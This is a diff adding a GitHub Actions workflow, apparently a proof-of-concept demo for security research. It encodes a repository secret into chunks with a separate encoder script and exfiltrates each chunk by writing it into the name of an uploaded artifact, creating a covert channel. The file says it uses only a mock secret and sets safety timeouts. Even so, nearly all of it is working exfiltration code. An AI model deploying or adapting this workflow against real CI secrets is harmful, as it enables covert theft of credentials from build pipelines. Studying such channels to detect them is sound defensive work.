@@ -1,0 +1,83 @@
+name: "Channel: Artifacts"
+
+on:
+  workflow_dispatch:
+    inputs:
+      max_chunks:
+        description: "Max chunks to exfiltrate (Demo Limit)"
+        default: "8"
+        required: true
+
+jobs:
+  prepare:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5 # Safety Timeout
+    outputs:
+      matrix: ${{ steps.set-matrix.outputs.matrix }}
+    steps:
+      - name: Demo Banner
+        run: |
+          echo "::notice::DEMO MODE ACTIVE. No real secrets are used."
+          echo "::notice::This workflow demonstrates artifact-based exfiltration."
+      
+      - uses: actions/checkout@v4
+      
+      - name: Generate Payload Matrix
+        id: set-matrix
+        env:
+          MOCK_SECRET: ${{ secrets.MOCK_SECRET }}
+          MAX_CHUNKS: ${{ inputs.max_chunks || '8' }}
+        run: |
+          set -euo pipefail # Strict Mode
+          
+          if [ -z "${MOCK_SECRET:-}" ]; then
+            echo "::warning::MOCK_SECRET not set. Using fallback."
+            export MOCK_SECRET="DEMO_FALLBACK_SECRET"
+          fi
+          
+          echo "[*] Generating payload (Max Chunks: $MAX_CHUNKS)..."
+          
+          # 1. Run canonical encoder
+          # We purposefully LIMIT the number of chunks to keep the demo fast.
+          python3 poc/encoder.py --output chunks.txt --max-chunks "$MAX_CHUNKS" --demo-mode
+          
+          # 2. Convert chunks to JSON Matrix
+          python3 -c '
+          import json
+          import sys
+          
+          try:
+              with open("chunks.txt", "r") as f:
+                  content = f.read().strip()
+                  chunks = content.split(" ") if content else []
+              
+              matrix_data = [{"i": i, "c": c} for i, c in enumerate(chunks)]
+              print(f"matrix={json.dumps(matrix_data)}")
+          except Exception as e:
+              print(f"Error: {e}", file=sys.stderr)
+              sys.exit(1)
+          ' >> "$GITHUB_OUTPUT"
+
+  exfiltrate:
+    needs: prepare
+    runs-on: ubuntu-latest
+    timeout-minutes: 5 # Safety Timeout
+    if: needs.prepare.outputs.matrix != '[]'
+    strategy:
+      matrix:
+        chunk: ${{ fromJson(needs.prepare.outputs.matrix) }}
+      max-parallel: 5 
+    steps:
+      - name: Stage Artifact
+        run: |
+          set -euo pipefail
+          mkdir -p staging
+          echo "." > staging/data.bin
+      
+      - name: exfil-${{ matrix.chunk.i }}
+        uses: actions/upload-artifact@v4
+        with:
+          # Name Format: cc1_<RUN_ID>_<IDX>_<CHUNK>
+          name: cc1_${{ github.run_id }}_${{ matrix.chunk.i }}_${{ matrix.chunk.c }}
+          path: staging/data.bin
+          retention-days: 1
